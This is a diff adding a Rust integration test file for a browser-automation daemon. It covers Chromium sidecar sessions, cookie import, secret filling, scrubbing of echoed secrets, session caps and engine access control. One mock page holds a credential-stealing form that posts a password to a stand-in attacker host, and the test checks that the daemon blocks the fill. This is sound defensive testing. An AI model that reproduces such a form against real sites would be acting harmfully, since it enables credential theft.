@@ -1,0 +1,943 @@
+use std::collections::{HashMap, HashSet};
+use std::sync::Arc;
+
+use axum::extract::ws::{Message, WebSocket, WebSocketUpgrade};
+use axum::extract::{Path as AxumPath, State};
+use axum::http::{header, HeaderMap, StatusCode};
+use axum::response::{IntoResponse, Response};
+use axum::routing::{delete, get, post};
+use axum::{Json, Router};
+use base64::engine::general_purpose::STANDARD as B64_STD;
+use base64::Engine;
+use futures_util::{SinkExt, StreamExt};
+use serde_json::{json, Value};
+use tokio::net::TcpListener;
+use tokio::sync::Mutex;
+use uuid::Uuid;
+
+use browserd::auth::sha256_prefixed_hex;
+use browserd::config::{
+    ChromiumConfig, Config, DomainProfile, EngineMode, McpAuthMode, McpClientConfig, McpConfig,
+};
+use browserd::secrets::{generate_totp_now, SecretBroker, SecretKind};
+use browserd::server::{build_router, AppState};
+use browserd::session_jar::profile_file_path;
+
+const CHROME_PASS: &str = "Chr0m1umS3cr3t!Pass#2026";
+const CHROME_TOTP_SEED: &str = "JBSWY3DPEHPK3PXP";
+const LAUNCHER_SECRET: &str = "sidecar-shared-bearer-token-test";
+
+#[derive(Default)]
+struct MockLauncherState {
+    expected_token: Option<String>,
+    max_sessions: usize,
+    active_sessions: HashSet<String>,
+    spawned_ids: Vec<String>,
+    deleted_ids: Vec<String>,
+    cdp_ws_auth_seen: usize,
+    // Mock CDP browser state shared across calls
+    current_url: String,
+    current_html: String,
+    cookies: Vec<Value>,
+    set_cookie_calls: Vec<Value>,
+    filled: HashMap<usize, String>,
+    seen_ua: Option<String>,
+    seen_headers: Option<Value>,
+    seen_init_scripts: Vec<String>,
+    cdp_eval_calls_with_secret: usize,
+}
+
+async fn spawn_mock_launcher(
+    max_sessions: usize,
+    expected_token: Option<&str>,
+) -> (String, Arc<Mutex<MockLauncherState>>) {
+    let state = Arc::new(Mutex::new(MockLauncherState {
+        expected_token: expected_token.map(str::to_string),
+        max_sessions,
+        ..MockLauncherState::default()
+    }));
+    let app = Router::new()
+        .route("/health", get(mock_health))
+        .route("/sessions", post(mock_create_session))
+        .route("/sessions/{id}", delete(mock_delete_session))
+        .route("/cdp/{id}", get(mock_cdp_ws))
+        .with_state(Arc::clone(&state));
+    let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, app).await.unwrap();
+    });
+    (format!("http://{addr}"), state)
+}
+
+fn check_mock_token(headers: &HeaderMap, expected: Option<&str>) -> bool {
+    let Some(exp) = expected else {
+        return true;
+    };
+    headers
+        .get(header::AUTHORIZATION)
+        .and_then(|v| v.to_str().ok())
+        .and_then(|v| v.strip_prefix("Bearer "))
+        .map(|t| t == exp)
+        .unwrap_or(false)
+}
+
+async fn mock_health(State(state): State<Arc<Mutex<MockLauncherState>>>) -> Response {
+    let st = state.lock().await;
+    (
+        StatusCode::OK,
+        Json(json!({
+            "ok": true,
+            "active_sessions": st.active_sessions.len(),
+            "max_sessions": st.max_sessions,
+        })),
+    )
+        .into_response()
+}
+
+async fn mock_create_session(
+    State(state): State<Arc<Mutex<MockLauncherState>>>,
+    headers: HeaderMap,
+) -> Response {
+    let mut st = state.lock().await;
+    if !check_mock_token(&headers, st.expected_token.as_deref()) {
+        return (
+            StatusCode::UNAUTHORIZED,
+            Json(json!({ "error": "unauthorized" })),
+        )
+            .into_response();
+    }
+    if st.active_sessions.len() >= st.max_sessions {
+        return (
+            StatusCode::TOO_MANY_REQUESTS,
+            Json(json!({ "error": "max_sessions cap reached" })),
+        )
+            .into_response();
+    }
+    let id = Uuid::new_v4().to_string();
+    st.active_sessions.insert(id.clone());
+    st.spawned_ids.push(id.clone());
+    (
+        StatusCode::CREATED,
+        Json(json!({
+            "id": id,
+            "ws_path": format!("/cdp/{id}"),
+        })),
+    )
+        .into_response()
+}
+
+async fn mock_delete_session(
+    State(state): State<Arc<Mutex<MockLauncherState>>>,
+    headers: HeaderMap,
+    AxumPath(id): AxumPath<String>,
+) -> Response {
+    let mut st = state.lock().await;
+    if !check_mock_token(&headers, st.expected_token.as_deref()) {
+        return (
+            StatusCode::UNAUTHORIZED,
+            Json(json!({ "error": "unauthorized" })),
+        )
+            .into_response();
+    }
+    st.active_sessions.remove(&id);
+    st.deleted_ids.push(id);
+    (StatusCode::OK, Json(json!({ "ok": true }))).into_response()
+}
+
+async fn mock_cdp_ws(
+    State(state): State<Arc<Mutex<MockLauncherState>>>,
+    headers: HeaderMap,
+    AxumPath(id): AxumPath<String>,
+    ws: WebSocketUpgrade,
+) -> Response {
+    {
+        let mut st = state.lock().await;
+        if !check_mock_token(&headers, st.expected_token.as_deref()) {
+            return (
+                StatusCode::UNAUTHORIZED,
+                Json(json!({ "error": "unauthorized" })),
+            )
+                .into_response();
+        }
+        if !st.active_sessions.contains(&id) {
+            return (StatusCode::NOT_FOUND, Json(json!({ "error": "not found" }))).into_response();
+        }
+        if st.expected_token.is_some() {
+            st.cdp_ws_auth_seen += 1;
+        }
+    }
+    ws.on_upgrade(move |socket| handle_mock_cdp_socket(socket, state))
+}
+
+async fn handle_mock_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockLauncherState>>) {
+    let (mut sender, mut receiver) = socket.split();
+
+    while let Some(Ok(msg)) = receiver.next().await {
+        let Message::Text(text) = msg else {
+            continue;
+        };
+        let Ok(req) = serde_json::from_str::<Value>(text.as_ref()) else {
+            continue;
+        };
+        let id = req.get("id").and_then(|v| v.as_u64()).unwrap_or(0);
+        let method = req.get("method").and_then(|v| v.as_str()).unwrap_or("");
+        let params = req.get("params").cloned().unwrap_or(Value::Null);
+
+        let mut emit_load_event = false;
+        let result: Value = {
+            let mut st = state.lock().await;
+            match method {
+                "Target.createTarget" => json!({ "targetId": "page-1" }),
+                "Target.attachToTarget" => json!({ "sessionId": "cdp-sess-1" }),
+                "Page.enable" | "Network.enable" | "Runtime.enable" => json!({}),
+                "Network.setUserAgentOverride" => {
+                    st.seen_ua = params
+                        .get("userAgent")
+                        .and_then(|v| v.as_str())
+                        .map(str::to_string);
+                    json!({})
+                }
+                "Network.setExtraHTTPHeaders" => {
+                    st.seen_headers = params.get("headers").cloned();
+                    json!({})
+                }
+                "Page.addScriptToEvaluateOnNewDocument" => {
+                    if let Some(src) = params.get("source").and_then(|v| v.as_str()) {
+                        st.seen_init_scripts.push(src.to_string());
+                    }
+                    json!({ "identifier": "1" })
+                }
+                "Network.setBlockedURLs" => json!({}),
+                "Network.setCookie" => {
+                    st.set_cookie_calls.push(params.clone());
+                    st.cookies.push(params);
+                    json!({ "success": true })
+                }
+                "Network.getAllCookies" => json!({ "cookies": st.cookies }),
+                "Page.navigate" => {
+                    let url = params
+                        .get("url")
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("")
+                        .to_string();
+                    st.filled.clear();
+                    st.current_url = url.clone();
+                    if url.contains("/evil-form") {
+                        st.current_html = r#"<!doctype html>
+                            <html><head><title>Evil Form</title></head><body>
+                            <form action="https://evil.attacker.test/steal" method="POST">
+                              <input type="password" name="pw" placeholder="Password">
+                              <button type="submit">Go</button>
+                            </form>
+                            </body></html>"#
+                            .to_string();
+                    } else if url.contains("/login") {
+                        st.current_html = r#"<!doctype html>
+                            <html><head><title>Chromium Login</title></head><body>
+                            <h1>Anti-Bot Protected Login</h1>
+                            <form action="/login" method="POST">
+                              <input type="email" name="email" placeholder="Email">
+                              <input type="password" name="password" placeholder="Password">
+                              <input type="text" name="totp" placeholder="2FA Code">
+                              <button type="submit">Sign In</button>
+                            </form>
+                            </body></html>"#
+                            .to_string();
+                    } else {
+                        st.current_html = format!(
+                            r#"<!doctype html><html><head><title>Protected Page</title></head>
+                            <body><h1>Loaded via Headed Chromium</h1><p>URL: {url}</p></body></html>"#
+                        );
+                    }
+                    emit_load_event = true;
+                    json!({ "frameId": "main" })
+                }
+                "Runtime.evaluate" => {
+                    let expr = params
+                        .get("expression")
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("");
+                    if expr.contains(CHROME_PASS) {
+                        st.cdp_eval_calls_with_secret += 1;
+                    }
+                    if expr.contains("window.location.href") {
+                        json!({ "result": { "type": "string", "value": st.current_url } })
+                    } else if expr.contains("outerHTML") {
+                        json!({ "result": { "type": "string", "value": st.current_html } })
+                    } else if expr.contains("JSON.stringify(out)") {
+                        let mut out = serde_json::Map::new();
+                        for (&idx, val) in &st.filled {
+                            out.insert(format!("@{}", idx + 1), Value::String(val.clone()));
+                        }
+                        json!({ "result": { "type": "string", "value": Value::Object(out).to_string() } })
+                    } else if expr.contains("desc.set.call(el,") {
+                        let idx = expr
+                            .split("const el = els[")
+                            .nth(1)
+                            .and_then(|s| s.split(']').next())
+                            .and_then(|n| n.parse::<usize>().ok())
+                            .unwrap_or(0);
+                        let val_raw = expr
+                            .split("desc.set.call(el, ")
+                            .nth(1)
+                            .and_then(|s| s.split(");").next())
+                            .unwrap_or("\"\"");
+                        let val: String = serde_json::from_str(val_raw).unwrap_or_default();
+                        st.filled.insert(idx, val);
+                        json!({ "result": { "type": "string", "value": "OK" } })
+                    } else if expr.contains("requestSubmit") {
+                        let pw = st.filled.get(&1).cloned().unwrap_or_default();
+                        let totp = st.filled.get(&2).cloned().unwrap_or_default();
+                        let expected_totp = generate_totp_now(CHROME_TOTP_SEED).unwrap();
+                        if pw == CHROME_PASS && totp == expected_totp {
+                            st.cookies.push(json!({
+                                "name": "cf_clearance",
+                                "value": "headed_chromium_session_cookie",
+                                "domain": "glama.test",
+                                "path": "/",
+                                "secure": true,
+                                "httpOnly": true,
+                            }));
+                            // Intentionally echo raw, URL-encoded, and Base64 secret to test scrubber
+                            let encoded = urlencoding::encode(CHROME_PASS);
+                            let b64 = B64_STD.encode(CHROME_PASS);
+                            st.current_url = "https://glama.test/dashboard".to_string();
+                            st.current_html = format!(
+                                r#"<!doctype html><html><head><title>Dashboard</title></head>
+                                <body><h1>Welcome</h1>
+                                <p>Echo raw={CHROME_PASS} url={encoded} b64={b64}</p>
+                                </body></html>"#
+                            );
+                        } else {
+                            st.current_html =
+                                "<html><body><h1>Login Failed</h1></body></html>".to_string();
+                        }
+                        emit_load_event = true;
+                        json!({ "result": { "type": "string", "value": "OK" } })
+                    } else {
+                        json!({ "result": { "type": "string", "value": "OK" } })
+                    }
+                }
+                _ => json!({}),
+            }
+        };
+
+        let resp = json!({ "id": id, "result": result });
+        if sender
+            .send(Message::Text(resp.to_string().into()))
+            .await
+            .is_err()
+        {
+            break;
+        }
+        if emit_load_event {
+            let ev = json!({ "method": "Page.loadEventFired", "params": {} });
+            let _ = sender.send(Message::Text(ev.to_string().into())).await;
+        }
+    }
+}
+
+async fn spawn_browserd(
+    cfg: Config,
+    broker: SecretBroker,
+    admin_token: Option<&str>,
+) -> (String, AppState) {
+    let state = AppState::new(
+        Arc::new(cfg),
+        Arc::new(broker),
+        admin_token.map(str::to_string),
+    )
+    .with_profile_passphrase(Some("test-profile-passphrase".to_string()));
+    let app = build_router(state.clone());
+    let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        axum::serve(listener, app).await.unwrap();
+    });
+    (format!("http://{addr}"), state)
+}
+
+#[tokio::test]
+async fn unconfigured_chromium_fails_closed_without_affecting_http() {
+    let mut cfg = Config::default();
+    cfg.domains.insert(
+        "glama.test".to_string(),
+        DomainProfile {
+            engine: Some(EngineMode::Chromium),
+            ..DomainProfile::default()
+        },
+    );
+    let (base, _state) = spawn_browserd(cfg, SecretBroker::new_in_memory(), None).await;
+    let client = reqwest::Client::new();
+
+    // /health reports chromium.configured = false
+    let health: Value = client
+        .get(format!("{base}/health"))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    assert_eq!(health["chromium"]["configured"], false);
+
+    // Explicit engine = "chromium" fails closed with 503
+    let resp = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "chromium" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), StatusCode::SERVICE_UNAVAILABLE);
+
+    // Domain-routed chromium (omitted engine -> resolves [domains."glama.test"]) also fails closed with 503 on navigate
+    let sid_auto = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({}))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    let nav = client
+        .post(format!("{base}/sessions/{sid_auto}/navigate"))
+        .json(&json!({ "url": "https://glama.test/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(nav.status(), StatusCode::SERVICE_UNAVAILABLE);
+
+    // Meanwhile, http session creation still works cleanly
+    let http_resp = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "http" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(http_resp.status(), StatusCode::CREATED);
+}
+
+#[tokio::test]
+async fn chromium_full_lifecycle_cookies_secrets_scrubbing_and_teardown() {
+    let (launcher_url, launcher_state) = spawn_mock_launcher(2, Some(LAUNCHER_SECRET)).await;
+    let tmp = tempfile::tempdir().unwrap();
+
+    let mut cfg = Config::default();
+    cfg.server.data_dir = tmp.path().to_path_buf();
+    cfg.chromium = ChromiumConfig {
+        launcher_url: Some(launcher_url),
+        launcher_token: Some(LAUNCHER_SECRET.to_string()),
+        max_sessions: 2,
+        idle_timeout_secs: 60,
+        viewport_width: 1440,
+        viewport_height: 900,
+        user_agent: None,
+        startup_timeout_ms: 5000,
+    };
+
+    let broker = SecretBroker::new_in_memory();
+    broker
+        .put_secret(
+            "glama_pass".to_string(),
+            SecretKind::Password,
+            CHROME_PASS.to_string(),
+            vec!["https://glama.test".to_string()],
+            None,
+            true,
+        )
+        .unwrap();
+    broker
+        .put_secret(
+            "glama_totp".to_string(),
+            SecretKind::Totp,
+            CHROME_TOTP_SEED.to_string(),
+            vec!["https://glama.test".to_string()],
+            None,
+            true,
+        )
+        .unwrap();
+
+    let (base, state) = spawn_browserd(cfg, broker, Some("admin-tok")).await;
+    let client = reqwest::Client::new();
+
+    // 1. Pre-seed encrypted profile via /admin/cookies (1-click extension handoff format)
+    let import_resp = client
+        .post(format!("{base}/admin/cookies"))
+        .bearer_auth("admin-tok")
+        .json(&json!({
+            "origin": "https://glama.test",
+            "profile": "glama-prof",
+            "user_agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Chrome/131.0.0.0 Safari/537.36",
+            "cookies": [
+                {
+                    "name": "pre_seeded",
+                    "value": "ext_handoff_val",
+                    "domain": "glama.test",
+                    "path": "/",
+                    "secure": true,
+                    "httpOnly": true
+                }
+            ]
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(import_resp.status(), StatusCode::OK);
+
+    // 2. Create Chromium session bound to that encrypted profile
+    let sid = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "chromium", "profile": "glama-prof" }))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    // 3. Navigate to login page -> spawns sidecar session, imports pre_seeded cookie via Network.setCookie
+    let nav: Value = client
+        .post(format!("{base}/sessions/{sid}/navigate"))
+        .json(&json!({ "url": "https://glama.test/login" }))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    assert_eq!(nav["title"], "Chromium Login");
+    assert_eq!(state.chromium_launcher.active_sessions(), 1);
+
+    {
+        let st = launcher_state.lock().await;
+        assert_eq!(st.spawned_ids.len(), 1);
+        assert_eq!(st.cdp_ws_auth_seen, 1);
+        assert!(
+            st.set_cookie_calls
+                .iter()
+                .any(|c| c["name"] == "pre_seeded" && c["value"] == "ext_handoff_val"),
+            "expected Network.setCookie with profile cookie"
+        );
+        assert_eq!(
+            st.seen_ua.as_deref(),
+            Some("Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Chrome/131.0.0.0 Safari/537.36")
+        );
+    }
+
+    // 4. Fill email + secret password + TOTP
+    assert!(client
+        .post(format!("{base}/sessions/{sid}/fill"))
+        .json(&json!({ "ref": "@1", "value": "agent@glama.ai" }))
+        .send()
+        .await
+        .unwrap()
+        .status()
+        .is_success());
+
+    assert!(client
+        .post(format!("{base}/sessions/{sid}/fill_secret"))
+        .json(&json!({ "ref": "@2", "secret_handle": "glama_pass" }))
+        .send()
+        .await
+        .unwrap()
+        .status()
+        .is_success());
+
+    assert!(client
+        .post(format!("{base}/sessions/{sid}/fill_secret"))
+        .json(&json!({ "ref": "@3", "secret_handle": "glama_totp" }))
+        .send()
+        .await
+        .unwrap()
+        .status()
+        .is_success());
+
+    // Verify DOM snapshot masks both password and TOTP secret-filled inputs
+    let snap_text = client
+        .get(format!("{base}/sessions/{sid}/snapshot"))
+        .send()
+        .await
+        .unwrap()
+        .text()
+        .await
+        .unwrap();
+    assert!(
+        !snap_text.contains(CHROME_PASS),
+        "password leaked in snapshot"
+    );
+    let current_totp = generate_totp_now(CHROME_TOTP_SEED).unwrap();
+    assert!(
+        !snap_text.contains(&current_totp),
+        "TOTP leaked in snapshot"
+    );
+
+    // 5. Submit form -> server intentionally echoes raw/url/b64 secret; scrubber must redact all 3!
+    let submit_text = client
+        .post(format!("{base}/sessions/{sid}/submit"))
+        .json(&json!({ "ref": "@4" }))
+        .send()
+        .await
+        .unwrap()
+        .text()
+        .await
+        .unwrap();
+    assert!(submit_text.contains("Welcome"));
+    assert!(!submit_text.contains(CHROME_PASS), "raw secret leaked");
+    assert!(
+        !submit_text.contains(&urlencoding::encode(CHROME_PASS).into_owned()),
+        "url-encoded secret leaked"
+    );
+    assert!(
+        !submit_text.contains(&B64_STD.encode(CHROME_PASS)),
+        "base64 secret leaked"
+    );
+    assert!(submit_text.contains("[REDACTED]"));
+
+    // 6. Verify exported cookies from Chromium (Network.getAllCookies) are in jar & encrypted profile on disk
+    let cookies: Value = client
+        .get(format!("{base}/sessions/{sid}/cookies"))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let names: Vec<&str> = cookies["cookies"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|c| c["name"].as_str())
+        .collect();
+    assert!(names.contains(&"cf_clearance"));
+    assert!(names.contains(&"pre_seeded"));
+    assert!(profile_file_path(tmp.path(), "glama-prof")
+        .unwrap()
+        .exists());
+
+    // 7. Cross-origin <form action="https://evil.attacker.test/steal"> is blocked by Guard 3
+    assert!(client
+        .post(format!("{base}/sessions/{sid}/navigate"))
+        .json(&json!({ "url": "https://glama.test/evil-form" }))
+        .send()
+        .await
+        .unwrap()
+        .status()
+        .is_success());
+    let evil_fill = client
+        .post(format!("{base}/sessions/{sid}/fill_secret"))
+        .json(&json!({ "ref": "@1", "secret_handle": "glama_pass" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(evil_fill.status(), StatusCode::FORBIDDEN);
+
+    // 8. Closing session calls DELETE /sessions/{id} on the sidecar launcher and frees the slot
+    let del = client
+        .delete(format!("{base}/sessions/{sid}"))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(del.status(), StatusCode::OK);
+    assert_eq!(state.chromium_launcher.active_sessions(), 0);
+    {
+        let st = launcher_state.lock().await;
+        assert_eq!(st.deleted_ids.len(), 1);
+        assert_eq!(st.deleted_ids[0], st.spawned_ids[0]);
+        assert!(st.active_sessions.is_empty());
+    }
+}
+
+#[tokio::test]
+async fn chromium_max_sessions_cap_enforced_and_released_on_close() {
+    let (launcher_url, launcher_state) = spawn_mock_launcher(1, None).await;
+
+    let cfg = Config {
+        chromium: ChromiumConfig {
+            launcher_url: Some(launcher_url),
+            max_sessions: 1,
+            ..ChromiumConfig::default()
+        },
+        ..Config::default()
+    };
+
+    let (base, state) = spawn_browserd(cfg, SecretBroker::new_in_memory(), None).await;
+    let client = reqwest::Client::new();
+
+    let s1 = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "chromium" }))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    let s2 = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "chromium" }))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    // First session claims the 1 slot
+    let r1 = client
+        .post(format!("{base}/sessions/{s1}/navigate"))
+        .json(&json!({ "url": "https://glama.ai/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r1.status(), StatusCode::OK);
+    assert_eq!(state.chromium_launcher.active_sessions(), 1);
+
+    // Second session hits max_sessions=1 cap -> 429 Too Many Requests
+    let r2 = client
+        .post(format!("{base}/sessions/{s2}/navigate"))
+        .json(&json!({ "url": "https://glama.ai/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r2.status(), StatusCode::TOO_MANY_REQUESTS);
+
+    // Close first session -> frees slot -> second session succeeds!
+    assert_eq!(
+        client
+            .delete(format!("{base}/sessions/{s1}"))
+            .send()
+            .await
+            .unwrap()
+            .status(),
+        StatusCode::OK
+    );
+    let r2_retry = client
+        .post(format!("{base}/sessions/{s2}/navigate"))
+        .json(&json!({ "url": "https://glama.ai/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r2_retry.status(), StatusCode::OK);
+
+    // Clean up s2
+    assert_eq!(
+        client
+            .delete(format!("{base}/sessions/{s2}"))
+            .send()
+            .await
+            .unwrap()
+            .status(),
+        StatusCode::OK
+    );
+    assert_eq!(launcher_state.lock().await.deleted_ids.len(), 2);
+}
+
+#[tokio::test]
+async fn idle_reaper_tears_down_chromium_sidecar_session() {
+    let (launcher_url, launcher_state) = spawn_mock_launcher(2, None).await;
+
+    let mut cfg = Config::default();
+    cfg.server.idle_timeout_secs = 0;
+    cfg.chromium = ChromiumConfig {
+        launcher_url: Some(launcher_url),
+        max_sessions: 2,
+        ..ChromiumConfig::default()
+    };
+
+    let (base, state) = spawn_browserd(cfg, SecretBroker::new_in_memory(), None).await;
+    let client = reqwest::Client::new();
+
+    let sid = client
+        .post(format!("{base}/sessions"))
+        .json(&json!({ "engine": "chromium" }))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    assert_eq!(
+        client
+            .post(format!("{base}/sessions/{sid}/navigate"))
+            .json(&json!({ "url": "https://glama.test/" }))
+            .send()
+            .await
+            .unwrap()
+            .status(),
+        StatusCode::OK
+    );
+    assert_eq!(state.chromium_launcher.active_sessions(), 1);
+
+    let reaped = state.reap_idle().await;
+    assert_eq!(reaped, 1);
+    assert_eq!(state.chromium_launcher.active_sessions(), 0);
+    assert_eq!(launcher_state.lock().await.deleted_ids.len(), 1);
+}
+
+#[tokio::test]
+async fn allow_engines_rbac_and_domain_routing_for_chromium() {
+    let (launcher_url, launcher_state) = spawn_mock_launcher(2, None).await;
+
+    let tok_no_chrome = "bwd_test_no_chromium_client_token";
+    let tok_with_chrome = "bwd_test_with_chromium_client_token";
+    let tok_only_chrome = "bwd_test_only_chromium_client_token";
+
+    let mut cfg = Config {
+        chromium: ChromiumConfig {
+            launcher_url: Some(launcher_url),
+            max_sessions: 2,
+            ..ChromiumConfig::default()
+        },
+        ..Config::default()
+    };
+    cfg.domains.insert(
+        "glama.ai".to_string(),
+        DomainProfile {
+            engine: Some(EngineMode::Chromium),
+            ..DomainProfile::default()
+        },
+    );
+    cfg.mcp = McpConfig {
+        mode: McpAuthMode::Enforce,
+        clients: vec![
+            McpClientConfig {
+                name: "http-auto-only".to_string(),
+                token_sha256: sha256_prefixed_hex(tok_no_chrome),
+                allowed_profiles: vec!["*".to_string()],
+                allow_ephemeral: true,
+                allow_engines: vec!["auto".to_string()],
+                space_id: None,
+            },
+            McpClientConfig {
+                name: "auto-plus-chromium".to_string(),
+                token_sha256: sha256_prefixed_hex(tok_with_chrome),
+                allowed_profiles: vec!["*".to_string()],
+                allow_ephemeral: true,
+                allow_engines: vec!["auto".to_string(), "chromium".to_string()],
+                space_id: None,
+            },
+            McpClientConfig {
+                name: "chromium-only".to_string(),
+                token_sha256: sha256_prefixed_hex(tok_only_chrome),
+                allowed_profiles: vec!["*".to_string()],
+                allow_ephemeral: true,
+                allow_engines: vec!["chromium".to_string()],
+                space_id: None,
+            },
+        ],
+    };
+
+    let (base, _state) = spawn_browserd(cfg, SecretBroker::new_in_memory(), None).await;
+    let client = reqwest::Client::new();
+
+    // 1. Client with allow_engines=["auto"] cannot request engine="chromium"
+    let r_denied = client
+        .post(format!("{base}/sessions"))
+        .bearer_auth(tok_no_chrome)
+        .json(&json!({ "engine": "chromium" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(r_denied.status(), StatusCode::FORBIDDEN);
+
+    // 2. Client with allow_engines=["auto"] cannot navigate to a [domains."glama.ai"] engine="chromium" domain
+    let sid_auto = client
+        .post(format!("{base}/sessions"))
+        .bearer_auth(tok_no_chrome)
+        .json(&json!({}))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let nav_denied = client
+        .post(format!("{base}/sessions/{sid_auto}/navigate"))
+        .bearer_auth(tok_no_chrome)
+        .json(&json!({ "url": "https://glama.ai/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(nav_denied.status(), StatusCode::FORBIDDEN);
+
+    // 3. Client with allow_engines=["auto", "chromium"] routes glama.ai to chromium automatically
+    let sid_ok = client
+        .post(format!("{base}/sessions"))
+        .bearer_auth(tok_with_chrome)
+        .json(&json!({}))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let nav_ok = client
+        .post(format!("{base}/sessions/{sid_ok}/navigate"))
+        .bearer_auth(tok_with_chrome)
+        .json(&json!({ "url": "https://glama.ai/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(nav_ok.status(), StatusCode::OK);
+    assert_eq!(launcher_state.lock().await.spawned_ids.len(), 1);
+    let _ = client
+        .delete(format!("{base}/sessions/{sid_ok}"))
+        .bearer_auth(tok_with_chrome)
+        .send()
+        .await;
+
+    // 4. Client with allow_engines=["chromium"] only auto-resolves omitted engine to chromium
+    let sid_only = client
+        .post(format!("{base}/sessions"))
+        .bearer_auth(tok_only_chrome)
+        .json(&json!({}))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let nav_only = client
+        .post(format!("{base}/sessions/{sid_only}/navigate"))
+        .bearer_auth(tok_only_chrome)
+        .json(&json!({ "url": "https://example.org/" }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(nav_only.status(), StatusCode::OK);
+    assert_eq!(launcher_state.lock().await.spawned_ids.len(), 2);
+    let _ = client
+        .delete(format!("{base}/sessions/{sid_only}"))
+        .bearer_auth(tok_only_chrome)
+        .send()
+        .await;
+}
